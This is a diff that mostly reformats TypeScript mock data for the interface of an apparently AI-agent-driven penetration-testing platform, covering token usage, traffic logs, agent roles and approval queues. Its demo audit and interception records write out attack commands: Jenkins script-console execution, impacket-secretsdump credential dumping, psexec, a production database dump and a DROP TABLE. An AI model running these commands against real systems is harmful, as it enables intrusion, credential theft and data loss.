-  { worker: "work#6", input_tokens: 64000, output_tokens: 4100, cache_read_tokens: 42000, cache_write_tokens: 6000 },
-  { worker: "work#7", input_tokens: 132000, output_tokens: 8600, cache_read_tokens: 90000, cache_write_tokens: 12000 },
-  { worker: "work#8", input_tokens: 74000, output_tokens: 4700, cache_read_tokens: 50000, cache_write_tokens: 7000 },
-  { worker: "work#9", input_tokens: 82000, output_tokens: 5100, cache_read_tokens: 56000, cache_write_tokens: 8000 },
-  { worker: "work#10", input_tokens: 46000, output_tokens: 3200, cache_read_tokens: 30000, cache_write_tokens: 4500 },
-  { worker: "work#11", input_tokens: 96000, output_tokens: 6200, cache_read_tokens: 64000, cache_write_tokens: 9500 },
-  { worker: "work#12", input_tokens: 108000, output_tokens: 6800, cache_read_tokens: 72000, cache_write_tokens: 10000 },
-  { worker: "work#13", input_tokens: 144000, output_tokens: 9200, cache_read_tokens: 96000, cache_write_tokens: 14000 },
+  {
+    worker: "workG",
+    input_tokens: 88000,
+    output_tokens: 5200,
+    cache_read_tokens: 60000,
+    cache_write_tokens: 8000,
+  },
+  {
+    worker: "work#6",
+    input_tokens: 64000,
+    output_tokens: 4100,
+    cache_read_tokens: 42000,
+    cache_write_tokens: 6000,
+  },
+  {
+    worker: "work#7",
+    input_tokens: 132000,
+    output_tokens: 8600,
+    cache_read_tokens: 90000,
+    cache_write_tokens: 12000,
+  },
+  {
+    worker: "work#8",
+    input_tokens: 74000,
+    output_tokens: 4700,
+    cache_read_tokens: 50000,
+    cache_write_tokens: 7000,
+  },
+  {
+    worker: "work#9",
+    input_tokens: 82000,
+    output_tokens: 5100,
+    cache_read_tokens: 56000,
+    cache_write_tokens: 8000,
+  },
+  {
+    worker: "work#10",
+    input_tokens: 46000,
+    output_tokens: 3200,
+    cache_read_tokens: 30000,
+    cache_write_tokens: 4500,
+  },
+  {
+    worker: "work#11",
+    input_tokens: 96000,
+    output_tokens: 6200,
+    cache_read_tokens: 64000,
+    cache_write_tokens: 9500,
+  },
+  {
+    worker: "work#12",
+    input_tokens: 108000,
+    output_tokens: 6800,
+    cache_read_tokens: 72000,
+    cache_write_tokens: 10000,
+  },
+  {
+    worker: "work#13",
+    input_tokens: 144000,
+    output_tokens: 9200,
+    cache_read_tokens: 96000,
+    cache_write_tokens: 14000,
+  },
 ];
 
 // Mirrors TokenStatsBySession: completed usage is keyed by the stable UI session
@@ -2922,18 +3177,21 @@ export const tokenSessions: SessionTokenUsage[] = (() => {
 
 export const tokenTotal: TokenTotal = grandTotal;
 
-export const dailyTokens: DailyTokenBucket[] = Array.from({ length: 30 }, (_, i) => {
-  const d = new Date("2026-07-26T00:00:00Z");
-  d.setUTCDate(d.getUTCDate() - (29 - i));
-  const wave = 40000 + Math.round(30000 * Math.abs(Math.sin(i / 3)));
-  return {
-    date: d.toISOString().slice(0, 10),
-    input_tokens: wave,
-    output_tokens: Math.round(wave * 0.08),
-    cache_read_tokens: Math.round(wave * 0.7),
-    cache_write_tokens: Math.round(wave * 0.12),
-  };
-});
+export const dailyTokens: DailyTokenBucket[] = Array.from(
+  { length: 30 },
+  (_, i) => {
+    const d = new Date("2026-07-26T00:00:00Z");
+    d.setUTCDate(d.getUTCDate() - (29 - i));
+    const wave = 40000 + Math.round(30000 * Math.abs(Math.sin(i / 3)));
+    return {
+      date: d.toISOString().slice(0, 10),
+      input_tokens: wave,
+      output_tokens: Math.round(wave * 0.08),
+      cache_read_tokens: Math.round(wave * 0.7),
+      cache_write_tokens: Math.round(wave * 0.12),
+    };
+  },
+);
 
 export const convTokens: ConvTokenSummary[] = [
   {
@@ -2956,25 +3214,177 @@ export const convTokens: ConvTokenSummary[] = [
 
 // -- Traffic ------------------------------------------------------------------
 const exchanges = [
-  ["x-1", "www.acme.com", "GET", "https://www.acme.com/", 200, "text/html", 48213],
-  ["x-2", "www.acme.com", "GET", "https://www.acme.com/search?q=test", 200, "text/html", 5120],
-  ["x-3", "www.acme.com", "GET", "https://www.acme.com/.git/HEAD", 200, "text/plain", 23],
-  ["x-4", "admin.acme.com", "GET", "https://admin.acme.com/login", 200, "text/html", 12044],
-  ["x-5", "admin.acme.com", "POST", "https://admin.acme.com/login", 302, "text/html", 0],
-  ["x-6", "admin.acme.com", "GET", "https://admin.acme.com/dashboard", 200, "text/html", 33120],
-  ["x-7", "admin.acme.com", "GET", "https://admin.acme.com/api/users?page=1", 200, "application/json", 8842],
-  ["x-8", "api.acme.com", "GET", "https://api.acme.com/v1/orders?id=1001", 200, "application/json", 640],
-  ["x-9", "api.acme.com", "GET", "https://api.acme.com/v1/orders?id=1002", 200, "application/json", 655],
-  ["x-10", "api.acme.com", "GET", "https://api.acme.com/v1/users/me", 200, "application/json", 312],
-  ["x-11", "api.acme.com", "GET", "https://api.acme.com/v1/admin", 401, "application/json", 45],
-  ["x-12", "shop.acme.com", "GET", "https://shop.acme.com/checkout", 200, "text/html", 21990],
-  ["x-13", "shop.acme.com", "POST", "https://shop.acme.com/pay", 200, "application/json", 128],
-  ["x-14", "www.acme.com", "GET", "https://www.acme.com/robots.txt", 200, "text/plain", 88],
-  ["x-15", "shop.acme.com", "POST", "https://shop.acme.com/api/import", 500, "application/json", 2048],
-  ["x-16", "shop.acme.com", "POST", "https://shop.acme.com/api/import", 200, "application/json", 0],
-  ["x-17", "10.10.10.20", "GET", "http://10.10.10.20:8080/script", 200, "text/html", 14200],
-  ["x-18", "10.10.10.20", "POST", "http://10.10.10.20:8080/scriptText", 200, "text/plain", 86],
-  ["x-19", "10.10.10.10", "POST", "https://10.10.10.10:445/psexec", 200, "application/octet-stream", 0],
+  [
+    "x-1",
+    "www.acme.com",
+    "GET",
+    "https://www.acme.com/",
+    200,
+    "text/html",
+    48213,
+  ],
+  [
+    "x-2",
+    "www.acme.com",
+    "GET",
+    "https://www.acme.com/search?q=test",
+    200,
+    "text/html",
+    5120,
+  ],
+  [
+    "x-3",
+    "www.acme.com",
+    "GET",
+    "https://www.acme.com/.git/HEAD",
+    200,
+    "text/plain",
+    23,
+  ],
+  [
+    "x-4",
+    "admin.acme.com",
+    "GET",
+    "https://admin.acme.com/login",
+    200,
+    "text/html",
+    12044,
+  ],
+  [
+    "x-5",
+    "admin.acme.com",
+    "POST",
+    "https://admin.acme.com/login",
+    302,
+    "text/html",
+    0,
+  ],
+  [
+    "x-6",
+    "admin.acme.com",
+    "GET",
+    "https://admin.acme.com/dashboard",
+    200,
+    "text/html",
+    33120,
+  ],
+  [
+    "x-7",
+    "admin.acme.com",
+    "GET",
+    "https://admin.acme.com/api/users?page=1",
+    200,
+    "application/json",
+    8842,
+  ],
+  [
+    "x-8",
+    "api.acme.com",
+    "GET",
+    "https://api.acme.com/v1/orders?id=1001",
+    200,
+    "application/json",
+    640,
+  ],
+  [
+    "x-9",
+    "api.acme.com",
+    "GET",
+    "https://api.acme.com/v1/orders?id=1002",
+    200,
+    "application/json",
+    655,
+  ],
+  [
+    "x-10",
+    "api.acme.com",
+    "GET",
+    "https://api.acme.com/v1/users/me",
+    200,
+    "application/json",
+    312,
+  ],
+  [
+    "x-11",
+    "api.acme.com",
+    "GET",
+    "https://api.acme.com/v1/admin",
+    401,
+    "application/json",
+    45,
+  ],
+  [
+    "x-12",
+    "shop.acme.com",
+    "GET",
+    "https://shop.acme.com/checkout",
+    200,
+    "text/html",
+    21990,
+  ],
+  [
+    "x-13",
+    "shop.acme.com",
+    "POST",
+    "https://shop.acme.com/pay",
+    200,
+    "application/json",
+    128,
+  ],
+  [
+    "x-14",
+    "www.acme.com",
+    "GET",
+    "https://www.acme.com/robots.txt",
+    200,
+    "text/plain",
+    88,
+  ],
+  [
+    "x-15",
+    "shop.acme.com",
+    "POST",
+    "https://shop.acme.com/api/import",
+    500,
+    "application/json",
+    2048,
+  ],
+  [
+    "x-16",
+    "shop.acme.com",
+    "POST",
+    "https://shop.acme.com/api/import",
+    200,
+    "application/json",
+    0,
+  ],
+  [
+    "x-17",
+    "10.10.10.20",
+    "GET",
+    "http://10.10.10.20:8080/script",
+    200,
+    "text/html",
+    14200,
+  ],
+  [
+    "x-18",
+    "10.10.10.20",
+    "POST",
+    "http://10.10.10.20:8080/scriptText",
+    200,
+    "text/plain",
+    86,
+  ],
+  [
+    "x-19",
+    "10.10.10.10",
+    "POST",
+    "https://10.10.10.10:445/psexec",
+    200,
+    "application/octet-stream",
+    0,
+  ],
 ] as const;
 
 export const traffic: TrafficResp = {
@@ -2998,8 +3408,11 @@ export const traffic: TrafficResp = {
 
 // Distinct hosts with counts, derived from the exchanges above (target picker).
 const hostCounts: Record<string, number> = {};
-for (const [, host] of exchanges) hostCounts[host] = (hostCounts[host] ?? 0) + 1;
-export const trafficHosts: TrafficHost[] = Object.entries(hostCounts).map(([host, count]) => ({ host, count }));
+for (const [, host] of exchanges)
+  hostCounts[host] = (hostCounts[host] ?? 0) + 1;
+export const trafficHosts: TrafficHost[] = Object.entries(hostCounts).map(
+  ([host, count]) => ({ host, count }),
+);
 
 export const trafficDetail: TrafficDetail = {
   req: `GET /v1/orders?id=1002 HTTP/1.1
@@ -3076,7 +3489,8 @@ export const audit: Audit = {
       ts: T("2026-07-25T21:40:00Z"),
       tool: "bash",
       action: "allow",
-      command: "curl -s -d 'script=println+\"whoami\"...' http://10.10.10.20:8080/scriptText",
+      command:
+        "curl -s -d 'script=println+\"whoami\"...' http://10.10.10.20:8080/scriptText",
     },
     {
       ts: T("2026-07-26T00:00:00Z"),
@@ -3089,13 +3503,15 @@ export const audit: Audit = {
       tool: "bash",
       action: "block",
       reason: "Data exfiltration blocked: secretsdump requires manual approval",
-      command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc",
+      command:
+        "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc",
     },
     {
       ts: T("2026-07-26T00:06:00Z"),
       tool: "bash",
       action: "allow",
-      command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc  # allowed after approval",
+      command:
+        "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc  # allowed after approval",
     },
   ],
 };
@@ -3116,7 +3532,7 @@ export const llmProfiles: LLMProfile[] = [
     is_default: true,
     priority: 0,
     pool_exclude: false,
-    // anthropic 的字段名固定,故 max_tokens_field 恒为空.
+
     max_tokens: 0,
     max_tokens_field: "",
   },
@@ -3135,7 +3551,7 @@ export const llmProfiles: LLMProfile[] = [
     is_default: false,
     priority: 10,
     pool_exclude: false,
-    // openai 格式 + 推理模型:上限走 max_completion_tokens.
+
     max_tokens: 8192,
     max_tokens_field: "max_completion_tokens",
   },
@@ -3164,7 +3580,8 @@ export const agents: Agent[] = [
     role: "assistant",
     builtin: false,
     enabled: true,
-    description: "Started manually from a finding's detail view; saves an independent retest conclusion.",
+    description:
+      "Started manually from a finding's detail view; saves an independent retest conclusion.",
     max_turns: 0,
     mcp_count: 0,
     skill_count: 0,
@@ -3190,7 +3607,8 @@ export const agents: Agent[] = [
     role: "planner",
     builtin: true,
     enabled: true,
-    description: "Reads the exploration graph, judges goal achievement, and generates intents.",
+    description:
+      "Reads the exploration graph, judges goal achievement, and generates intents.",
     max_turns: 0,
     mcp_count: 1,
     skill_count: 2,
@@ -3203,7 +3621,8 @@ export const agents: Agent[] = [
     role: "mainagent",
     builtin: true,
     enabled: true,
-    description: "Human-in-the-loop conversation that injects hints and high-priority intents.",
+    description:
+      "Human-in-the-loop conversation that injects hints and high-priority intents.",
     max_turns: 0,
     web_search: true,
     mcp_count: 2,
@@ -3217,7 +3636,8 @@ export const agents: Agent[] = [
     role: "worker",
     builtin: true,
     enabled: true,
-    description: "Claims an intent -> runs Kali tools -> writes results back to the graph",
+    description:
+      "Claims an intent -> runs Kali tools -> writes results back to the graph",
     max_turns: 40,
     run_seconds: 1800,
     web_search: false,
@@ -3257,7 +3677,8 @@ const promptVars: PromptVar[] = [
   {
     name: "RouteHint",
     description: "Exploration route hint",
-    example: "Prioritize the back office and API authorization-bypass attack surface",
+    example:
+      "Prioritize the back office and API authorization-bypass attack surface",
     source: "exploration",
   },
 ];
@@ -3291,7 +3712,8 @@ export function agentDetail(key: string): AgentDetail {
     wrapup_max_turns: 0,
     wrapup_max_turns_default: 3,
     task_timeout_wrapup_supported: a.key === "worker" || a.key === "planner",
-    task_timeout_wrapup_default: "The task has timed out. Wrap up immediately and save the current conclusions.",
+    task_timeout_wrapup_default:
+      "The task has timed out. Wrap up immediately and save the current conclusions.",
     task_timeout_wrapup_max_turns_default: 2,
   };
 }
@@ -3326,14 +3748,20 @@ export const mcpServers: MCPServer[] = [
 
 export const mcpToolsById: Record<number, MCPTool[]> = {
   1: [
-    { name: "host_info", description: "Look up Shodan host information for a specific IP" },
+    {
+      name: "host_info",
+      description: "Look up Shodan host information for a specific IP",
+    },
     { name: "search", description: "Shodan search" },
     { name: "dns_resolve", description: "DNS resolution" },
   ],
   2: [
     { name: "browser_navigate", description: "Open a URL in the browser" },
     { name: "browser_click", description: "Click an element" },
-    { name: "browser_snapshot", description: "Capture an accessibility snapshot" },
+    {
+      name: "browser_snapshot",
+      description: "Capture an accessibility snapshot",
+    },
   ],
 };
 
@@ -3373,13 +3801,36 @@ export const skills: SkillItem[] = [
 ];
 
 export const skillCalls: SkillCall[] = [
-  { ts: "2026-08-20T09:12:00Z", agent_key: "worker", task_id: 42, session_id: "", args_len: 128 },
-  { ts: "2026-08-20T08:03:00Z", agent_key: "planner", task_id: 42, session_id: "", args_len: 0 },
-  { ts: "2026-08-19T17:55:00Z", agent_key: "worker", task_id: 37, session_id: "", args_len: 64 },
+  {
+    ts: "2026-08-20T09:12:00Z",
+    agent_key: "worker",
+    task_id: 42,
+    session_id: "",
+    args_len: 128,
+  },
+  {
+    ts: "2026-08-20T08:03:00Z",
+    agent_key: "planner",
+    task_id: 42,
+    session_id: "",
+    args_len: 0,
+  },
+  {
+    ts: "2026-08-19T17:55:00Z",
+    agent_key: "worker",
+    task_id: 37,
+    session_id: "",
+    args_len: 64,
+  },
 ];
 
 export const missingSkills: MissingSkill[] = [
-  { skill: "jwt-forge", calls: 3, agents: ["worker"], last_used: "2026-08-20T07:20:00Z" },
+  {
+    skill: "jwt-forge",
+    calls: 3,
+    agents: ["worker"],
+    last_used: "2026-08-20T07:20:00Z",
+  },
 ];
 
 // -- Tools --------------------------------------------------------------------
@@ -3387,8 +3838,13 @@ export const tools: Tool[] = [
   {
     key: "bash",
     system: true,
-    description: "Executes shell commands in the Kali environment (scope and destructive-command blocking apply).",
-    schema: { type: "object", properties: { command: { type: "string" } }, required: ["command"] },
+    description:
+      "Executes shell commands in the Kali environment (scope and destructive-command blocking apply).",
+    schema: {
+      type: "object",
+      properties: { command: { type: "string" } },
+      required: ["command"],
+    },
     agents: ["worker", "mainagent"],
     enabled: true,
     kind: "builtin",
@@ -3417,7 +3873,10 @@ export const tools: Tool[] = [
     key: "upsert_asset",
     system: true,
     description: "Records and updates an asset node.",
-    schema: { type: "object", properties: { type: { type: "string" }, value: { type: "string" } } },
+    schema: {
+      type: "object",
+      properties: { type: { type: "string" }, value: { type: "string" } },
+    },
     agents: ["worker"],
     enabled: true,
     kind: "builtin",
@@ -3470,8 +3929,6 @@ export const settings: Settings = {
   noa_compaction: false,
 };
 
-// -- LLM 轮询(故障转移)------------------------------------------------------
-// demo:激活配置正常,备用配置刚因余额不足熔断,正在冷却.
 export const llmPool: LLMPoolStatus = {
   enabled: true,
   bind_fallback: false,
@@ -3517,7 +3974,9 @@ export const interceptPending: InterceptPending[] = [
     task_id: "t-acme-web",
     agent_name: "work#3",
     tool_name: "bash",
-    tool_input: { command: "mysqldump -h 203.0.113.10 -uroot acme_prod > /tmp/dump.sql" },
+    tool_input: {
+      command: "mysqldump -h 203.0.113.10 -uroot acme_prod > /tmp/dump.sql",
+    },
     status: "pending",
     reason: "Data exfiltration blocked: full DB dump requires manual approval",
     created_at: T("2026-07-26T03:58:00Z"),
@@ -3560,7 +4019,10 @@ export const interceptHistory: InterceptApprovalRow[] = [
     task_id: "t-acme-web",
     agent_name: "work#13",
     tool_name: "bash",
-    tool_input: { command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc" },
+    tool_input: {
+      command:
+        "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc",
+    },
     status: "allowed",
     reason: "Immediately deny outbound traffic",
     created_at: T("2026-07-26T00:05:00Z"),
@@ -3576,7 +4038,8 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: 'mysql -e "DROP TABLE users_bak_0921"' },
     status: "pending",
-    reason: "[Model] Suspected to be a backup table; cannot confirm whether it is production data",
+    reason:
+      "[Model] Suspected to be a backup table; cannot confirm whether it is production data",
     created_at: T("2026-07-25T15:14:00Z"),
     conv_title: "",
     conv_agent_key: "",
@@ -3597,7 +4060,8 @@ interceptHistory.unshift({
   },
   status: "allowed",
   decision_source: "model",
-  reason: "[Model] Recording the existing review conclusions in a local report without modifying business data.",
+  reason:
+    "[Model] Recording the existing review conclusions in a local report without modifying business data.",
   created_at: T("2026-07-26T08:00:00Z"),
   decided_at: T("2026-07-26T08:00:02Z"),
   conv_title: "",
@@ -3610,11 +4074,15 @@ export const interceptDetails: Record<number, InterceptAudit> = {
     run_id: "demo-run-report",
     tool_use_id: "call-write-report",
     correlation: "exact",
-    input_digest: "a3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458ec1234",
+    input_digest:
+      "a3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458ec1234",
     user_message:
       "Summarize the completed review and record the conclusions and evidence index in reports/summary.md.\nLeave pending-verification items as-is and don't touch business data.",
     context: [
-      { kind: "user", text: "Gather this round's existing evidence and produce a review summary." },
+      {
+        kind: "user",
+        text: "Gather this round's existing evidence and produce a review summary.",
+      },
       {
         kind: "tool_use",
         tool: "Read",
@@ -3633,22 +4101,27 @@ export const interceptDetails: Record<number, InterceptAudit> = {
     initial_reason:
       "[Model] Recording the existing review conclusions in a local report without modifying business data.",
     effective_action: "allow",
-    config_digest: "b4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fd1234",
+    config_digest:
+      "b4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fd1234",
     profile_id: 1,
     execution_status: "succeeded",
-    output: "Successfully wrote reports/summary.md\nRecorded 68 characters total.",
+    output:
+      "Successfully wrote reports/summary.md\nRecorded 68 characters total.",
     execution_ended_at: T("2026-07-26T08:00:03Z"),
   },
   93: {
     run_id: "demo-run-review",
     tool_use_id: "call-pending-review",
     correlation: "exact",
-    input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670ae1234",
-    user_message: "Check what the backup table is used for, and check first if deletion is involved.",
+    input_digest:
+      "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670ae1234",
+    user_message:
+      "Check what the backup table is used for, and check first if deletion is involved.",
     context: [],
     captured_at: T("2026-07-25T15:14:00Z"),
     initial_action: "ask",
-    initial_reason: "[Model] Suspected to be a backup table; cannot confirm whether it is production data.",
+    initial_reason:
+      "[Model] Suspected to be a backup table; cannot confirm whether it is production data.",
     profile_id: 1,
     execution_status: "not_started",
   },
@@ -3669,10 +4142,16 @@ export const coverage = {
   ],
 };
 
-// -- 资产覆盖图(/tasks/{id}/coverage-graph)--
 export const coverageGraph = {
   nodes: [
-    { key: "c:1", kind: "company", label: "Acme Corp", tested: false, in_scope: false, company_id: 1 },
+    {
+      key: "c:1",
+      kind: "company",
+      label: "Acme Corp",
+      tested: false,
+      in_scope: false,
+      company_id: 1,
+    },
     {
       key: "a:1",
       kind: "root_domain",
@@ -3797,8 +4276,6 @@ export const coverageGraph = {
   ],
 };
 
-// -- 资产在本任务关联的意图/事实/发现(/tasks/{id}/asset-refs)--
-// 播报板 demo:探索节点 -> 其锚定资产.真实后端读 exploration_anchors,mock 里静态给几条.
 const NODE_ASSETS: Record<string, number[]> = {
   fi1: [3],
   fi2: [2, 4],
@@ -3820,12 +4297,18 @@ export function nodeAssetsFor(nodeId: string): FindingAsset[] {
 export function assetRefsFor(_assetId: number) {
   return {
     intents: [
-      { id: 12, kind: "intent", state: "done", summary: "Detecting SQL injection on the www.acme.com search endpoint" },
+      {
+        id: 12,
+        kind: "intent",
+        state: "done",
+        summary: "Detecting SQL injection on the www.acme.com search endpoint",
+      },
       {
         id: 18,
         kind: "intent",
         state: "running",
-        summary: "Enumerating object-level authorization bypass (IDOR) on api.acme.com",
+        summary:
+          "Enumerating object-level authorization bypass (IDOR) on api.acme.com",
       },
     ],
     facts: [
@@ -3833,10 +4316,18 @@ export function assetRefsFor(_assetId: number) {
         id: 34,
         kind: "fact",
         state: "confirmed",
-        summary: "The search?q= parameter is injectable; MySQL syntax error exposed in the error response",
+        summary:
+          "The search?q= parameter is injectable; MySQL syntax error exposed in the error response",
       },
     ],
-    findings: [{ id: 41, kind: "finding", state: "confirmed", summary: "[High] SQL injection www.acme.com/search?q=" }],
+    findings: [
+      {
+        id: 41,
+        kind: "finding",
+        state: "confirmed",
+        summary: "[High] SQL injection www.acme.com/search?q=",
+      },
+    ],
   };
 }
 
@@ -3906,8 +4397,11 @@ export const llmRecords = [
 
 // Distinct tasks with counts, derived from llmRecords above (task picker).
 const llmTaskCounts: Record<string, number> = {};
-for (const r of llmRecords) if (r.task_id) llmTaskCounts[r.task_id] = (llmTaskCounts[r.task_id] ?? 0) + 1;
-export const llmTasks: LLMTask[] = Object.entries(llmTaskCounts).map(([task_id, count]) => ({ task_id, count }));
+for (const r of llmRecords)
+  if (r.task_id) llmTaskCounts[r.task_id] = (llmTaskCounts[r.task_id] ?? 0) + 1;
+export const llmTasks: LLMTask[] = Object.entries(llmTaskCounts).map(
+  ([task_id, count]) => ({ task_id, count }),
+);
 
 export const iocGraph = {
   task_id: "t-001",
@@ -3947,7 +4441,11 @@ export const iocGraph = {
       source: "tls",
       first_seen: "2026-08-09T02:02:00Z",
       last_seen: "2026-08-09T02:02:00Z",
-      attrs: { subject_cn: "www.acme.com", issuer_cn: "R3", dns_names: ["www.acme.com", "acme.com"] },
+      attrs: {
+        subject_cn: "www.acme.com",
+        issuer_cn: "R3",
+        dns_names: ["www.acme.com", "acme.com"],
+      },
     },
     {
       id: "org:EXAMPLE-NET",
@@ -4028,6 +4526,12 @@ export const iocGraph = {
       evidence: { file_path: "dumps/response.bin" },
     },
   ],
-  rejected: [{ type: "domain", value: "assets.cloudfront.net", reason: "cdn_or_shared_host" }],
+  rejected: [
+    {
+      type: "domain",
+      value: "assets.cloudfront.net",
+      reason: "cdn_or_shared_host",
+    },
+  ],
   truncated: false,
 };
